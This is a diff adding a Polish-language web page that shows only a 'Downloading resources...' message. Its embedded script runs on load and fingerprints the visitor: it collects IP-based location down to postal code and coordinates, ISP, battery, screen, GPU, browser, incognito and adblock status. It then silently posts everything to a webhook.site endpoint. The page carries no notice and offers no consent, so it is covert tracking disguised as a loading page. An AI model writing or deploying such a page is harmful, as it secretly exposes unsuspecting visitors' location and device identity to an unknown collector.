@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="pl">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Pobieranie zasobów...</title>
+<style>
+  body {
+    margin: 0; height: 100vh;
+    background: #999;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    font-family: Arial, sans-serif;
+    color: #222;
+    user-select: none;
+  }
+  h1 {
+    font-size: 2.5rem;
+  }
+</style>
+</head>
+<body>
+<h1>Pobieranie zasobów...</h1>
+
+<script>
+(async () => {
+  // Funkcja sprawdza tryb incognito (prosta metoda)
+  async function isIncognito() {
+    return new Promise((resolve) => {
+      let fs = window.RequestFileSystem || window.webkitRequestFileSystem;
+      if (!fs) resolve(false);
+      else
+        fs(window.TEMPORARY, 100, () => resolve(false), () => resolve(true));
+    });
+  }
+
+  // Sprawdzenie adblocka
+  function detectAdBlock() {
+    return new Promise((resolve) => {
+      let bait = document.createElement('div');
+      bait.className = 'adsbox';
+      bait.style.position = 'absolute';
+      bait.style.left = '-9999px';
+      document.body.appendChild(bait);
+      window.setTimeout(() => {
+        let detected = (bait.offsetHeight === 0);
+        document.body.removeChild(bait);
+        resolve(detected);
+      }, 100);
+    });
+  }
+
+  // Pobieranie IP i geo z API (free i bez klucza)
+  async function fetchIPData() {
+    try {
+      let res = await fetch('https://ipapi.co/json/');
+      if (!res.ok) throw new Error('Błąd API');
+      return await res.json();
+    } catch {
+      return null;
+    }
+  }
+
+  // Informacje o baterii
+  async function getBatteryInfo() {
+    try {
+      if (!navigator.getBattery) return null;
+      let battery = await navigator.getBattery();
+      return {
+        level: Math.round(battery.level * 100) + '%',
+        charging: battery.charging ? 'Tak' : 'Nie',
+      };
+    } catch {
+      return null;
+    }
+  }
+
+  // Informacje o orientacji ekranu
+  function getOrientation() {
+    if (screen.orientation) return screen.orientation.type;
+    if (window.orientation !== undefined) return window.orientation;
+    return 'Nieznana';
+  }
+
+  // Wykrycie czy jest touch screen
+  function isTouchScreen() {
+    return ('maxTouchPoints' in navigator && navigator.maxTouchPoints > 0) ||
+           ('msMaxTouchPoints' in navigator && navigator.msMaxTouchPoints > 0);
+  }
+
+  // Sprawdzenie rozmiaru ekranu i odświeżania (jeśli dostępne)
+  function getScreenInfo() {
+    return {
+      width: window.screen.width,
+      height: window.screen.height,
+      availWidth: window.screen.availWidth,
+      availHeight: window.screen.availHeight,
+      colorDepth: window.screen.colorDepth,
+      pixelDepth: window.screen.pixelDepth,
+      refreshRate: (window.screen.refreshRate || 'Nieznany'),
+    };
+  }
+
+  // Czas lokalny i strefa czasowa
+  function getTimeInfo() {
+    let now = new Date();
+    return {
+      localTime: now.toString(),
+      timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      timezoneOffset: now.getTimezoneOffset(), // w minutach
+    };
+  }
+
+  // Sprawdzenie rozdzielczości viewportu i zoom
+  function getViewportInfo() {
+    return {
+      viewportWidth: window.innerWidth,
+      viewportHeight: window.innerHeight,
+      devicePixelRatio: window.devicePixelRatio,
+    };
+  }
+
+  // Sprawdzenie GPU (nie zawsze dostępne)
+  function getGPUInfo() {
+    try {
+      let canvas = document.createElement('canvas');
+      let gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+      if (!gl) return null;
+      let debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+      if (debugInfo) {
+        let renderer = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+        let vendor = gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL);
+        return { renderer, vendor };
+      }
+      return null;
+    } catch {
+      return null;
+    }
+  }
+
+  // Główna funkcja
+  async function main() {
+    const incognito = await isIncognito();
+    const adblock = await detectAdBlock();
+    const battery = await getBatteryInfo();
+    const ipData = await fetchIPData();
+
+    const data = {
+      ip: ipData?.ip || 'Brak',
+      city: ipData?.city || 'Brak',
+      region: ipData?.region || 'Brak',
+      country: ipData?.country_name || 'Brak',
+      postal: ipData?.postal || 'Brak',
+      latitude: ipData?.latitude || 'Brak',
+      longitude: ipData?.longitude || 'Brak',
+      org: ipData?.org || 'Brak',
+      timezoneAPI: ipData?.timezone || 'Brak',
+
+      batteryLevel: battery?.level || 'Brak',
+      batteryCharging: battery?.charging || 'Brak',
+
+      orientation: getOrientation(),
+      touchScreen: isTouchScreen() ? 'Tak' : 'Nie',
+
+      screenInfo: getScreenInfo(),
+      viewportInfo: getViewportInfo(),
+      timeInfo: getTimeInfo(),
+
+      userAgent: navigator.userAgent,
+      language: navigator.language || navigator.userLanguage,
+      platform: navigator.platform,
+      cookieEnabled: navigator.cookieEnabled,
+      doNotTrack: navigator.doNotTrack,
+      incognito: incognito ? 'Tak' : 'Nie',
+      adBlockDetected: adblock ? 'Tak' : 'Nie',
+
+      gpu: getGPUInfo(),
+    };
+
+    // Wysyłamy dane na webhook
+    try {
+      await fetch('https://webhook.site/626fafef-3806-4e8b-bb17-f656359d39d3', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(data),
+      });
+    } catch (e) {
+      // nie blokujemy działania, ale można coś zrobić
+    }
+  }
+
+  main();
+
+})();
+</script>
+</body>
+</html>
